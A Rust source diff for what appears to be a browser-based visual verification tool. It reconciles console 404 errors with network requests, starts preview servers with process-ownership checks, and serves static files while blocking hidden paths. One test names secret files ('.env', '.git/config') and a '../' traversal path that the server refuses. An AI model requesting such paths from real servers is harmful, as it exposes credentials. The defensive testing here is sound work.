+                                pending.state, pending.text, net.method, net.url
+                            )
+                        } else {
+                            format!(
+                                "[{}] console error: {} — {} {} ({})",
+                                pending.state, pending.text, net.method, net.url, net.status
+                            )
+                        });
+                        let already_present = out.iter().any(|f| {
+                            f.id != pending.finding_id
+                                && f.check == "console_errors"
+                                && f.message == resolved_msg
+                        });
+                        if already_present {
+                            out.retain(|f| {
+                                !(f.id == pending.finding_id
+                                    && f.message == pending.pending_message)
+                            });
+                        } else if let Some(finding) = out.iter_mut().find(|f| {
+                            f.id == pending.finding_id && f.message == pending.pending_message
+                        }) {
+                            finding.message = resolved_msg;
+                        }
+                    }
+                    continue;
+                }
+            }
+            after_req_id.push(pending);
+        }
+
+        // Pass B: status-only fallback for pending entries without `request_id` (only when in sync).
+        let mut remaining = Vec::with_capacity(after_req_id.len());
+        for pending in after_req_id {
+            if pending.request_id.is_some() || pending.entry_url.is_some() || !network_in_sync {
+                remaining.push(pending);
+                continue;
+            }
+            let Some(net_idx) = failed_network
+                .iter()
+                .position(|n| !n.used && n.status == 404)
+            else {
+                remaining.push(pending);
+                continue;
+            };
+            if out
+                .iter()
+                .any(|f| f.id == pending.finding_id && f.message == pending.pending_message)
+            {
+                failed_network[net_idx].used = true;
+                let net = &failed_network[net_idx];
+                let resolved_msg = scrub_text(&format!(
+                    "[{}] console error: {} — {} {}",
+                    pending.state, pending.text, net.method, net.url
+                ));
+                let already_present = out.iter().any(|f| {
+                    f.id != pending.finding_id
+                        && f.check == "console_errors"
+                        && f.message == resolved_msg
+                });
+                if already_present {
+                    out.retain(|f| {
+                        !(f.id == pending.finding_id && f.message == pending.pending_message)
+                    });
+                } else if let Some(finding) = out
+                    .iter_mut()
+                    .find(|f| f.id == pending.finding_id && f.message == pending.pending_message)
+                {
+                    finding.message = resolved_msg;
+                }
+            } else {
+                remaining.push(pending);
+            }
+        }
+        cursor.pending_404s = remaining;
+    }
+
+    for (probe_state, method, url, loader_id, console_text) in newly_suppressed_probes {
+        cursor.record_suppressed_favicon_probe(
+            &probe_state,
+            &method,
+            &url,
+            loader_id.as_deref(),
+            &console_text,
+        );
+    }
+
+    for (idx, item) in parsed.iter().enumerate() {
+        let pending_ids: Vec<&str> = cursor
+            .pending_404s
+            .iter()
+            .map(|p| p.finding_id.as_str())
+            .collect();
+        if let Some(clean_url) = item.entry_url.as_deref() {
+            let has_network_meta = matched_net[idx].is_some() || item.known_method.is_some();
+            let message = if let Some(net_idx) = matched_net[idx] {
+                let net = &failed_network[net_idx];
+                if item.text.contains(clean_url) {
+                    format!("[{state}] console error: {}", item.text)
+                } else {
+                    format!(
+                        "[{state}] console error: {} — {} {clean_url}",
+                        item.text, net.method
+                    )
+                }
+            } else if let Some(method) = item.known_method.as_deref() {
+                if item.text.contains(clean_url) {
+                    format!("[{state}] console error: {}", item.text)
+                } else if let Some(status) =
+                    item.known_status.filter(|s| item.status_hint != Some(*s))
+                {
+                    format!(
+                        "[{state}] console error: {} — {method} {clean_url} ({status})",
+                        item.text
+                    )
+                } else {
+                    format!(
+                        "[{state}] console error: {} — {method} {clean_url}",
+                        item.text
+                    )
+                }
+            } else if item.text.contains(clean_url) {
+                format!("[{state}] console error: {}", item.text)
+            } else {
+                format!("[{state}] console error: {} — {clean_url}", item.text)
+            };
+            // If this is an explicit `/favicon.ico` 404 whose request metadata has not arrived yet,
+            // keep it pending and distinct (blocking until verified browser-probe metadata arrives).
+            if !has_network_meta
+                && item.request_id.is_some()
+                && tamma_computer_use::browser::backend::is_auto_favicon_ico_url(clean_url)
+                && tamma_computer_use::browser::backend::is_potential_browser_favicon_404_message(
+                    item.text,
+                )
+            {
+                if let Some((finding_id, pending_message)) = push_pending_finding_with_seq(
+                    out,
+                    &mut cursor.next_finding_seq,
+                    "console_errors",
+                    "blocking",
+                    message,
+                ) {
+                    cursor.pending_404s.push(PendingConsole404 {
+                        finding_id,
+                        pending_message,
+                        state: state.to_owned(),
+                        text: item.text.to_owned(),
+                        request_id: item.request_id.clone(),
+                        entry_url: Some(clean_url.to_owned()),
+                    });
+                }
+            } else {
+                let _ = push_finding_with_seq(
+                    out,
+                    &mut cursor.next_finding_seq,
+                    "console_errors",
+                    "blocking",
+                    message,
+                    &pending_ids,
+                );
+            }
+            blocking_added += 1;
+        } else if let Some(net_idx) = matched_net[idx] {
+            let net = &failed_network[net_idx];
+            let message = if item.status_hint == Some(net.status) {
+                format!(
+                    "[{state}] console error: {} — {} {}",
+                    item.text, net.method, net.url
+                )
+            } else {
+                format!(
+                    "[{state}] console error: {} — {} {} ({})",
+                    item.text, net.method, net.url, net.status
+                )
+            };
+            let _ = push_finding_with_seq(
+                out,
+                &mut cursor.next_finding_seq,
+                "console_errors",
+                "blocking",
+                message,
+                &pending_ids,
+            );
+            blocking_added += 1;
+        } else if item.inline_urls.is_empty()
+            && item.status_hint == Some(404)
+            && is_network_console_message(item.text)
+        {
+            // Keep EVERY unresolved URL-less 404 distinct (no pre-reconciliation deduplication)
+            // and blocking so a late favicon response can never erase a sibling missing-script
+            // failure. Hold for reconciliation with later network events.
+            if let Some((finding_id, pending_message)) = push_pending_finding_with_seq(
+                out,
+                &mut cursor.next_finding_seq,
+                "console_errors",
+                "blocking",
+                format!("[{state}] console error: {} — URL unknown", item.text),
+            ) {
+                if item.request_id.is_some() || network_in_sync {
+                    cursor.pending_404s.push(PendingConsole404 {
+                        finding_id,
+                        pending_message,
+                        state: state.to_owned(),
+                        text: item.text.to_owned(),
+                        request_id: item.request_id.clone(),
+                        entry_url: None,
+                    });
+                }
+            }
+            blocking_added += 1;
+        } else {
+            let _ = push_finding_with_seq(
+                out,
+                &mut cursor.next_finding_seq,
+                "console_errors",
+                "blocking",
+                format!("[{state}] console error: {}", item.text),
+                &pending_ids,
+            );
+            blocking_added += 1;
+        }
+    }
+    blocking_added
 }
 
 fn capture_and_save(
@@ -2582,34 +6384,168 @@ pub fn resolve_interaction_url(
     }
 }
 
+#[derive(Debug)]
 enum AppResolveError {
     NoApp(String),
     StartFailed(String),
 }
 
+enum PreviewCommands {
+    Explicit(Vec<String>),
+    AutoDetected(Vec<Vec<String>>),
+    None,
+}
+
 fn resolve_app_under_test(
     preview_url: Option<String>,
-    preview_command: Option<Vec<String>>,
+    preview_commands: PreviewCommands,
     inspect_root: Option<&Path>,
     static_dir: Option<PathBuf>,
     agent_pids: &tamma_core::agent_pids::AgentPidRegistry,
 ) -> std::result::Result<(String, AppUnderTest), AppResolveError> {
-    if let Some(cmd) = preview_command {
-        let cwd = inspect_root.ok_or_else(|| {
-            AppResolveError::NoApp("preview_command configured without a project directory.".into())
-        })?;
-        return start_preview_command(cwd, &cmd, preview_url, agent_pids)
-            .map_err(AppResolveError::StartFailed);
+    resolve_app_under_test_with_timeout(
+        preview_url,
+        preview_commands,
+        inspect_root,
+        static_dir,
+        PREVIEW_START_TIMEOUT,
+        agent_pids,
+    )
+}
+
+fn resolve_app_under_test_with_timeout(
+    preview_url: Option<String>,
+    preview_commands: PreviewCommands,
+    inspect_root: Option<&Path>,
+    static_dir: Option<PathBuf>,
+    timeout: Duration,
+    agent_pids: &tamma_core::agent_pids::AgentPidRegistry,
+) -> std::result::Result<(String, AppUnderTest), AppResolveError> {
+    match preview_commands {
+        PreviewCommands::Explicit(cmd) => {
+            let cwd = inspect_root.ok_or_else(|| {
+                AppResolveError::NoApp(
+                    "preview_command configured without a project directory.".into(),
+                )
+            })?;
+            return start_preview_command_with_timeout(cwd, &cmd, preview_url, timeout, agent_pids)
+                .map_err(AppResolveError::StartFailed);
+        }
+        PreviewCommands::AutoDetected(candidates) => {
+            if let Some(cwd) = inspect_root {
+                // Share one overall startup budget across all candidates without starving the
+                // preferred first candidate: each candidate gets whatever remains of the budget,
+                // while candidates that exit early fail fast and leave the rest for fallbacks.
+                let overall_deadline = Instant::now() + timeout;
+                for cmd in &candidates {
+                    let remaining = overall_deadline.saturating_duration_since(Instant::now());
+                    if remaining.is_zero() {
+                        break;
+                    }
+                    match start_preview_command_with_timeout(cwd, cmd, None, remaining, agent_pids)
+                    {
+                        Ok(pair) => return Ok(pair),
+                        Err(err) => {
+                            tracing::warn!(
+                                command = %format_command_for_prompt(cmd),
+                                error = %err,
+                                "auto-detected preview candidate failed; trying next fallback"
+                            );
+                        }
+                    }
+                }
+            }
+            // Never turn a previously passing static-HTML or cleanly-skipping setup into a
+            // blocking setup failure when auto-detected scripts do not serve a local URL.
+            if let Some(dir) = static_dir {
+                return start_static_server_with_fallback(dir, inspect_root.map(Path::to_path_buf))
+                    .map_err(AppResolveError::StartFailed);
+            }
+            return Err(AppResolveError::NoApp(
+                "auto-detected preview scripts did not serve a local URL and no built page was found to open."
+                    .to_owned(),
+            ));
+        }
+        PreviewCommands::None => {}
     }
     if let Some(url) = preview_url {
         return Ok((url, AppUnderTest::ExternalUrl));
     }
     if let Some(dir) = static_dir {
-        return start_static_server(dir).map_err(AppResolveError::StartFailed);
+        return start_static_server_with_fallback(dir, inspect_root.map(Path::to_path_buf))
+            .map_err(AppResolveError::StartFailed);
     }
     Err(AppResolveError::NoApp(
         "no preview URL, preview command, or built page found to open.".to_owned(),
     ))
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ListenerOwnership {
+    /// OS probe confirmed at least one listener for this loopback target descends from `anchor`.
+    Owned,
+    /// OS probe succeeded, and no listener for this loopback target descends from `anchor`.
+    NotOwned,
+    /// OS listener probe is unavailable or failed on this platform/environment.
+    ProbeUnavailable,
+}
+
+fn parse_loopback_target(url: &str) -> Option<(tamma_providers::run_ports::TargetAddr, u16)> {
+    use std::net::{Ipv4Addr, Ipv6Addr};
+    use tamma_providers::run_ports::TargetAddr;
+    let rest = url
+        .strip_prefix("http://")
+        .or_else(|| url.strip_prefix("https://"))?;
+    let authority = rest.split(['/', '?', '#']).next()?;
+    let authority = authority.rsplit('@').next().unwrap_or(authority);
+    if let Some(v6_rest) = authority.strip_prefix('[') {
+        let (host, port_part) = v6_rest.split_once("]:")?;
+        let ip: Ipv6Addr = host.parse().ok()?;
+        if !ip.is_loopback() {
+            return None;
+        }
+        let port: u16 = port_part.parse().ok()?;
+        return Some((TargetAddr::V6(ip), port));
+    }
+    let (host, port_part) = authority.rsplit_once(':')?;
+    let port: u16 = port_part.parse().ok()?;
+    if host.eq_ignore_ascii_case("localhost") {
+        Some((TargetAddr::Localhost, port))
+    } else if let Ok(ip) = host.parse::<Ipv4Addr>() {
+        ip.is_loopback().then_some((TargetAddr::V4(ip), port))
+    } else {
+        None
+    }
+}
+
+fn check_url_listener_ownership(
+    url: &str,
+    anchor: tamma_providers::run_ports::ProcessAnchor,
+    probe: &dyn tamma_providers::run_ports::ListenerProbe,
+) -> ListenerOwnership {
+    use tamma_providers::run_ports::{
+        descends_from_anchor, listeners_for_target, IdentResult, NATIVE_PROBE_BUDGET,
+    };
+    let Some((target, port)) = parse_loopback_target(url) else {
+        return ListenerOwnership::NotOwned;
+    };
+    let snap = probe.snapshot(NATIVE_PROBE_BUDGET);
+    if snap.result != IdentResult::Ok {
+        return ListenerOwnership::ProbeUnavailable;
+    }
+    let lookup = listeners_for_target(&snap, target, port);
+    if lookup.result != IdentResult::Ok {
+        return ListenerOwnership::NotOwned;
+    }
+    let owned = lookup
+        .listeners
+        .iter()
+        .any(|rec| descends_from_anchor(rec.pid, anchor, &snap, probe, NATIVE_PROBE_BUDGET));
+    if owned {
+        ListenerOwnership::Owned
+    } else {
+        ListenerOwnership::NotOwned
+    }
 }
 
 /// Starts `preview_command` in its own process group, registers its PID in `agent_pids`, and
@@ -2632,6 +6568,26 @@ pub fn start_preview_command_with_timeout(
     timeout: Duration,
     agent_pids: &tamma_core::agent_pids::AgentPidRegistry,
 ) -> std::result::Result<(String, AppUnderTest), String> {
+    start_preview_command_with_probe(
+        cwd,
+        argv,
+        expected_url,
+        timeout,
+        agent_pids,
+        None,
+        &tamma_providers::run_ports::OsListenerProbe,
+    )
+}
+
+fn start_preview_command_with_probe(
+    cwd: &Path,
+    argv: &[String],
+    expected_url: Option<String>,
+    timeout: Duration,
+    agent_pids: &tamma_core::agent_pids::AgentPidRegistry,
+    ephemeral_port_override: Option<u16>,
+    probe: &dyn tamma_providers::run_ports::ListenerProbe,
+) -> std::result::Result<(String, AppUnderTest), String> {
     if let Some(u) = expected_url.as_deref() {
         if !is_loopback_url(u) {
             return Err(format!(
@@ -2643,7 +6599,17 @@ pub fn start_preview_command_with_timeout(
     let (program, args) = argv
         .split_first()
         .ok_or_else(|| "preview_command is empty".to_owned())?;
-    let mut cmd = Cmd::new(program);
+    // Seal an unattended data folder before anything runs; refuse when that fails.
+    agent_pids
+        .ensure_sealed()
+        .map_err(|e| format!("refused: cannot close unattended setup: {e}"))?;
+    let raw_path = tamma_core::tool_path::var_os("PATH")
+        .and_then(|p| p.into_string().ok())
+        .unwrap_or_default();
+    let resolved_program = crate::ports::resolve_program(program, cwd, &raw_path)
+        .map_err(|e| format!("failed to start preview_command: {e}"))?;
+    let sanitized_path = tamma_core::tool_path::sanitize(&raw_path);
+    let mut cmd = Cmd::new(&resolved_program);
     cmd.act_as("preview.run");
     cmd.args(args)
         .current_dir(tamma_core::paths::simplified(cwd))
@@ -2651,12 +6617,15 @@ pub fn start_preview_command_with_timeout(
         .stdin(Stdio::null())
         .stdout(Stdio::piped())
         .stderr(Stdio::piped());
+    cmd.env("PATH", &sanitized_path);
+    // `cmd.exe` and `CreateProcess` never look in the working folder for a program.
+    #[cfg(windows)]
+    cmd.env(tamma_core::tool_path::NO_CWD_EXE_SEARCH, "1");
     #[cfg(unix)]
     {
         cmd.process_group(0);
     }
     for key in [
-        "PATH",
         "HOME",
         "USERPROFILE",
         "SystemRoot",
@@ -2671,11 +6640,21 @@ pub fn start_preview_command_with_timeout(
             cmd.env(key, val);
         }
     }
+    let ephemeral_port = if expected_url.is_none() {
+        ephemeral_port_override.or_else(|| {
+            std::net::TcpListener::bind("127.0.0.1:0")
+                .ok()
+                .and_then(|l| l.local_addr().ok())
+                .map(|a| a.port())
+        })
+    } else {
+        None
+    };
+    if let Some(port) = ephemeral_port {
+        cmd.env("PORT", port.to_string());
+        cmd.env("HOST", "127.0.0.1");
+    }
     cmd.env(tamma_core::AGENT_SESSION_ENV, "1");
-    // Seal an unattended data folder before anything runs; refuse when that fails.
-    agent_pids
-        .ensure_sealed()
-        .map_err(|e| format!("refused: cannot close unattended setup: {e}"))?;
     let child = cmd
         .spawn_retrying()
         .map_err(|e| format!("failed to start preview_command: {e}"))?;
@@ -2683,6 +6662,7 @@ pub fn start_preview_command_with_timeout(
     // Wrap immediately in PreviewProcessGuard so the PID is registered in `agent_pids` before
     // any further work and any early return/timeout kills the whole group and unregisters it.
     let mut guard = PreviewProcessGuard::new(child, agent_pids);
+    let anchor = tamma_providers::run_ports::ProcessAnchor::capture_with(guard.pid(), probe);
 
     let (tx, rx) = std::sync::mpsc::channel::<String>();
     if let Some(stdout) = guard.child.stdout.take() {
@@ -2694,26 +6674,126 @@ pub fn start_preview_command_with_timeout(
     }
 
     let deadline = Instant::now() + timeout;
-    let mut discovered_url: Option<String> = None;
+    let mut discovered_urls: Vec<String> = Vec::new();
+    let mut saw_unowned_listener: Option<String> = None;
+    let ephemeral_url = ephemeral_port.map(|port| format!("http://127.0.0.1:{port}/"));
+
+    let record_url = |urls: &mut Vec<String>, url: String| {
+        if let Some(pos) = urls.iter().position(|u| u == &url) {
+            urls.remove(pos);
+        }
+        urls.push(url);
+        if urls.len() > 16 {
+            urls.remove(0);
+        }
+    };
+
     let url = loop {
         if let Ok(Some(status)) = guard.child.try_wait() {
             return Err(format!("preview_command exited early ({status})"));
         }
-        if let Ok(found) = rx.recv_timeout(Duration::from_millis(80)) {
-            discovered_url = Some(found);
-        }
-        if let Some(found) = discovered_url.as_ref() {
-            let target = expected_url.as_deref().unwrap_or(found.as_str());
-            if probe_loopback_ready(target) {
-                break target.to_owned();
+        let poll_wait = deadline
+            .saturating_duration_since(Instant::now())
+            .min(Duration::from_millis(80));
+        match rx.recv_timeout(poll_wait) {
+            Ok(found) => {
+                record_url(&mut discovered_urls, found);
+                while let Ok(more) = rx.try_recv() {
+                    record_url(&mut discovered_urls, more);
+                }
             }
-        } else if let Some(u) = expected_url.as_ref() {
+            Err(std::sync::mpsc::RecvTimeoutError::Disconnected) => {
+                // Streams closed: fail fast if the child already exited; otherwise pause briefly
+                // so a daemon that closed stdout/stderr does not busy-spin.
+                if let Ok(Some(status)) = guard.child.try_wait() {
+                    return Err(format!("preview_command exited early ({status})"));
+                }
+                std::thread::sleep(
+                    deadline
+                        .saturating_duration_since(Instant::now())
+                        .min(Duration::from_millis(25)),
+                );
+            }
+            Err(std::sync::mpsc::RecvTimeoutError::Timeout) => {}
+        }
+        if let Ok(Some(status)) = guard.child.try_wait() {
+            return Err(format!("preview_command exited early ({status})"));
+        }
+        if let Some(u) = expected_url.as_ref() {
             if probe_loopback_ready(u) {
                 break u.clone();
+            }
+        } else {
+            // 1. Check all logged loopback URLs (newest first). Require verified process-tree
+            //    ownership (where the OS probe is available): never accept a foreign listener on
+            //    a logged loopback URL, and never let an unresponsive logged URL block `$PORT`.
+            let mut owned_logged = None;
+            for cand in discovered_urls.iter().rev() {
+                if !probe_loopback_ready(cand) {
+                    continue;
+                }
+                match check_url_listener_ownership(cand, anchor, probe) {
+                    ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable => {
+                        owned_logged = Some(cand.clone());
+                        break;
+                    }
+                    ListenerOwnership::NotOwned => {
+                        saw_unowned_listener = Some(cand.clone());
+                    }
+                }
+            }
+            if let Some(ready_url) = owned_logged {
+                break ready_url;
+            }
+
+            // 2. Independently probe the injected `$PORT` even when the child logged other URLs,
+            //    and verify the listener belongs to our spawned process tree so an unrelated
+            //    process grabbing the released port cannot spoof readiness.
+            if let Some(fallback) = ephemeral_url.as_ref() {
+                if probe_loopback_ready(fallback) {
+                    match check_url_listener_ownership(fallback, anchor, probe) {
+                        ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable => {
+                            // Give stdout/stderr a brief window in case the server logged a URL
+                            // with a path that is also owned by this process tree and actively
+                            // answering.
+                            let grace = deadline
+                                .saturating_duration_since(Instant::now())
+                                .min(Duration::from_millis(120));
+                            if let Ok(found) = rx.recv_timeout(grace) {
+                                record_url(&mut discovered_urls, found);
+                                while let Ok(more) = rx.try_recv() {
+                                    record_url(&mut discovered_urls, more);
+                                }
+                                if let Some(logged_owned) =
+                                    discovered_urls.iter().rev().find(|cand| {
+                                        probe_loopback_ready(cand)
+                                            && matches!(
+                                                check_url_listener_ownership(cand, anchor, probe),
+                                                ListenerOwnership::Owned
+                                                    | ListenerOwnership::ProbeUnavailable
+                                            )
+                                    })
+                                {
+                                    break logged_owned.clone();
+                                }
+                            }
+                            break fallback.clone();
+                        }
+                        ListenerOwnership::NotOwned => {
+                            saw_unowned_listener = Some(fallback.clone());
+                        }
+                    }
+                }
             }
         }
         if Instant::now() >= deadline {
             drop(guard);
+            if let Some(unowned_url) = saw_unowned_listener {
+                return Err(format!(
+                    "timed out waiting for preview_command to serve a local URL owned by this process tree (a listener answered at {}, but it is not owned by the spawned preview process; for detached/container launchers such as docker compose, pm2, or setsid, configure preview_url explicitly)",
+                    strip_url_credentials(&unowned_url)
+                ));
+            }
             return Err("timed out waiting for preview_command to serve a local URL".to_owned());
         }
     };
@@ -2750,10 +6830,21 @@ fn probe_loopback_ready(url: &str) -> bool {
     TcpStream::connect_timeout(&addr, Duration::from_millis(200)).is_ok()
 }
 
+#[cfg(test)]
 fn start_static_server(root: PathBuf) -> std::result::Result<(String, AppUnderTest), String> {
+    start_static_server_with_fallback(root, None)
+}
+
+fn start_static_server_with_fallback(
+    root: PathBuf,
+    fallback_root: Option<PathBuf>,
+) -> std::result::Result<(String, AppUnderTest), String> {
     // Fixed now: a folder swapped for a link later can't move what is served.
     let root = std::fs::canonicalize(&root)
         .map_err(|e| format!("static preview folder unavailable: {e}"))?;
+    let fallback_root = fallback_root
+        .and_then(|fb| std::fs::canonicalize(&fb).ok())
+        .filter(|fb| root.starts_with(fb) && root != *fb);
     let listener = tamma_core::loopback_requests::bind_loopback()
         .map_err(|e| format!("failed to bind static preview server: {e}"))?;
     let addr = listener
@@ -2787,7 +6878,14 @@ fn start_static_server(root: PathBuf) -> std::result::Result<(String, AppUnderTe
                 while !stop_flag.load(Ordering::SeqCst) {
                     let pass = pending.pass();
                     for request in pass.heads {
-                        answer_static_request(request, &root, &access, &refusals, own_thread);
+                        answer_static_request_with_fallback(
+                            request,
+                            &root,
+                            fallback_root.as_deref(),
+                            &access,
+                            &refusals,
+                            own_thread,
+                        );
                     }
                     if !pass.busy {
                         pending.wait(Duration::from_millis(5));
@@ -2863,9 +6961,21 @@ fn own_thread(job: Box<dyn FnOnce() + Send>) -> std::io::Result<()> {
 
 /// Refuses a request without the token at once; serves the browser's on a thread `spawn` starts.
 /// If the system refuses the thread, the connection is closed unanswered and the server goes on.
+#[cfg(test)]
 fn answer_static_request(
     request: RequestHead,
     root: &Path,
+    access: &PreviewAccess,
+    refusals: &RefusalLog,
+    spawn: Spawn,
+) {
+    answer_static_request_with_fallback(request, root, None, access, refusals, spawn);
+}
+
+fn answer_static_request_with_fallback(
+    request: RequestHead,
+    root: &Path,
+    fallback_root: Option<&Path>,
     access: &PreviewAccess,
     refusals: &RefusalLog,
     spawn: Spawn,
@@ -2886,7 +6996,10 @@ fn answer_static_request(
         return;
     }
     let root = root.to_owned();
-    if let Err(error) = spawn(Box::new(move || serve_static_request(stream, &head, &root))) {
+    let fallback_root = fallback_root.map(Path::to_path_buf);
+    if let Err(error) = spawn(Box::new(move || {
+        serve_static_request(stream, &head, &root, fallback_root.as_deref())
+    })) {
         tracing::warn!(%error, "screen-check preview server could not start a thread for a request; closed it");
     }
 }
@@ -2901,7 +7014,61 @@ fn log_refusals(refused: u64) {
     }
 }
 
-fn serve_static_request(mut stream: TcpStream, req: &str, root: &Path) {
+/// Safe web-asset file lookup for static preview fallback under the project root (when
+/// `public/index.html` references sibling `/src/*.js` ES modules): blocks hidden path segments
+/// (`.git`, `.env`, `..`) and serves only explicit static web asset extensions strictly within
+/// `fallback_root`.
+fn resolve_static_asset(root: &Path, fallback_root: Option<&Path>, rel: &str) -> Option<PathBuf> {
+    if let Some(found) = std::fs::canonicalize(root.join(rel))
+        .ok()
+        .filter(|f| f.starts_with(root) && f.is_file())
+    {
+        return Some(found);
+    }
+    let fb = fallback_root?;
+    if rel.is_empty()
+        || rel.contains(['\\', '\0'])
+        || rel
+            .split('/')
+            .any(|seg| seg.is_empty() || seg.starts_with('.'))
+    {
+        return None;
+    }
+    let candidate = std::fs::canonicalize(fb.join(rel))
+        .ok()
+        .filter(|f| f.starts_with(fb) && f.is_file())?;
+    let ext = candidate
+        .extension()
+        .and_then(|e| e.to_str())
+        .map(str::to_ascii_lowercase);
+    matches!(
+        ext.as_deref(),
+        Some(
+            "js" | "mjs"
+                | "css"
+                | "html"
+                | "htm"
+                | "svg"
+                | "png"
+                | "jpg"
+                | "jpeg"
+                | "gif"
+                | "webp"
+                | "ico"
+                | "woff"
+                | "woff2"
+                | "map"
+        )
+    )
+    .then_some(candidate)
+}
+
+fn serve_static_request(
+    mut stream: TcpStream,
+    req: &str,
+    root: &Path,
+    fallback_root: Option<&Path>,
+) {
     let mut parts = req.lines().next().unwrap_or_default().split_whitespace();
     let method = parts.next().unwrap_or("GET");
     let raw_path = parts.next().unwrap_or("/");
@@ -2912,9 +7079,7 @@ fn serve_static_request(mut stream: TcpStream, req: &str, root: &Path) {
         path_only.trim_start_matches('/')
     };
     // `root` is the served folder's real path, taken when the server started.
-    let allowed = std::fs::canonicalize(root.join(rel))
-        .ok()
-        .filter(|f| f.starts_with(root) && f.is_file());
+    let allowed = resolve_static_asset(root, fallback_root, rel);
     let (status, ct, body) = match allowed.and_then(|f| std::fs::read(&f).ok().map(|b| (f, b))) {
         Some((f, bytes)) => ("200 OK", content_type_for(&f), bytes),
         None if rel == "favicon.ico" => ("204 No Content", "image/x-icon", Vec::new()),
@@ -3498,16 +7663,26 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let pid_file = tmp.path().join("grandchild.pid");
         let agent_pids = tamma_core::agent_pids::AgentPidRegistry::new();
-        // Bind a free port for a tiny listener or spawn a Python/shell server + background sleep child.
-        // We use `sh -c` which spawns a grandchild `sleep 60` in the same process group, prints a
-        // loopback URL served by a local TcpListener in this test, and waits.
-        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
-        let port = listener.local_addr().unwrap().port();
-        let script = format!(
-            "sleep 60 & echo $! > '{}'; echo 'http://127.0.0.1:{port}/'; wait",
-            pid_file.display()
+        // Spawn a Python preview server inside its own process group that also starts a
+        // grandchild `sleep 60`, writes the grandchild PID, binds a loopback listener owned by
+        // this process tree, and prints its URL.
+        let py_script = format!(
+            r#"
+import socket, subprocess, time
+gc = subprocess.Popen(["sleep", "60"])
+with open({pid_file:?}, "w") as f:
+    f.write(str(gc.pid))
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.bind(("127.0.0.1", 0))
+s.listen(5)
+port = s.getsockname()[1]
+print(f"http://127.0.0.1:{{port}}/", flush=True)
+while True:
+    time.sleep(1)
+"#,
+            pid_file = pid_file.to_string_lossy()
         );
-        let argv = vec!["sh".to_owned(), "-c".to_owned(), script];
+        let argv = vec!["python3".to_owned(), "-c".to_owned(), py_script];
         let (url, guard) = start_preview_command_with_timeout(
             tmp.path(),
             &argv,
@@ -3516,7 +7691,7 @@ mod tests {
             &agent_pids,
         )
         .expect("preview command should start");
-        assert!(url.contains(&port.to_string()));
+        assert!(url.starts_with("http://127.0.0.1:"), "{url}");
         let preview_pid = match &guard {
             AppUnderTest::PreviewProcess(g) => g.pid(),
             other => panic!("expected PreviewProcess, got {other:?}"),
@@ -3549,7 +7724,6 @@ mod tests {
 
         // Drop the guard -> entire process group (launcher + grandchild) must be dead and PID unregistered.
         drop(guard);
-        drop(listener);
         assert!(
             !agent_pids.contains(preview_pid),
             "preview_command PID must be unregistered after PreviewProcessGuard drop"
@@ -4148,5 +8322,3432 @@ mod rev580r6 {
             !source.contains(printing_a_request),
             "an assert message prints each request in full, and 8 of them hold the preview token"
         );
+    }
+
+    #[test]
+    fn format_review_brief_marks_screenshots_as_outside_worktree() {
+        let mut res = VisualVerifyResult::skipped_result("wf-1", "none", "none");
+        res.skipped = false;
+        res.passed = true;
+        res.screenshots.push(ScreenshotArtifact {
+            state: "initial".into(),
+            filename: "01-initial.png".into(),
+            artifact_rel_path: "artifacts/wf-1/visual-verify/01-initial.png".into(),
+            sha256: "abc".into(),
+            bytes: 123,
+            width: 1280,
+            height: 800,
+        });
+        let brief = format_review_brief(&res);
+        assert!(
+            brief.contains("outside the git worktree; do not read them with project file tools"),
+            "{brief}"
+        );
+    }
+
+    #[test]
+    fn static_preview_fallback_serves_sibling_web_assets_and_blocks_dotfiles_and_non_assets() {
+        let tmp = tempfile::tempdir().unwrap();
+        let public = tmp.path().join("public");
+        let src = tmp.path().join("src");
+        let hidden = tmp.path().join(".git");
+        std::fs::create_dir_all(&public).unwrap();
+        std::fs::create_dir_all(&src).unwrap();
+        std::fs::create_dir_all(&hidden).unwrap();
+        std::fs::write(public.join("index.html"), "<html></html>").unwrap();
+        std::fs::write(src.join("app.js"), "console.log('ok');").unwrap();
+        std::fs::write(tmp.path().join("package.json"), "{}").unwrap();
+        std::fs::write(tmp.path().join(".env"), "SECRET=1").unwrap();
+        std::fs::write(hidden.join("config"), "[core]").unwrap();
+
+        let root = std::fs::canonicalize(&public).unwrap();
+        let fb = std::fs::canonicalize(tmp.path()).unwrap();
+
+        assert_eq!(
+            resolve_static_asset(&root, Some(&fb), "index.html"),
+            Some(root.join("index.html"))
+        );
+        assert_eq!(
+            resolve_static_asset(&root, Some(&fb), "src/app.js"),
+            Some(fb.join("src/app.js"))
+        );
+        assert_eq!(resolve_static_asset(&root, Some(&fb), ".env"), None);
+        assert_eq!(resolve_static_asset(&root, Some(&fb), ".git/config"), None);
+        assert_eq!(resolve_static_asset(&root, Some(&fb), "package.json"), None);
+        assert_eq!(
+            resolve_static_asset(&root, Some(&fb), "../src/app.js"),
+            None
+        );
+    }
+
+    #[test]
+    fn collect_console_errors_reserves_explicit_urls_paginates_and_preserves_cursors() {
+        use tamma_computer_use::browser::backend::{ConsoleEntry, NetworkEntry};
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        let tmp = tempfile::tempdir().unwrap();
+        let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+        let mut cfg = RuntimeConfig::new(tmp.path().join("native"));
+        let mut backends = Backends::platform_default();
+        backends.browser = vec![Arc::new(fake.clone())];
+        cfg.backends = backends;
+        cfg.clock = Arc::new(ManualClock::new(0));
+        let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+        let session = rt
+            .browser
+            .open_headless_session("t-1", Some("http://127.0.0.1:4173/".into()))
+            .unwrap();
+
+        // 1. Reversed matching order: URL-less 404 appears BEFORE explicit-URL 404, while the
+        //    network log lists the explicit URL first. Explicit matches must be reserved first,
+        //    non-network errors containing "404" must not acquire a URL, and /favicon.ico?v=1
+        //    must be ignored.
+        fake.set_console(vec![
+            ConsoleEntry {
+                level: "error".into(),
+                text:
+                    "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                        .into(),
+                url: None,
+                request_id: None,
+            },
+            ConsoleEntry {
+                level: "error".into(),
+                text:
+                    "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                        .into(),
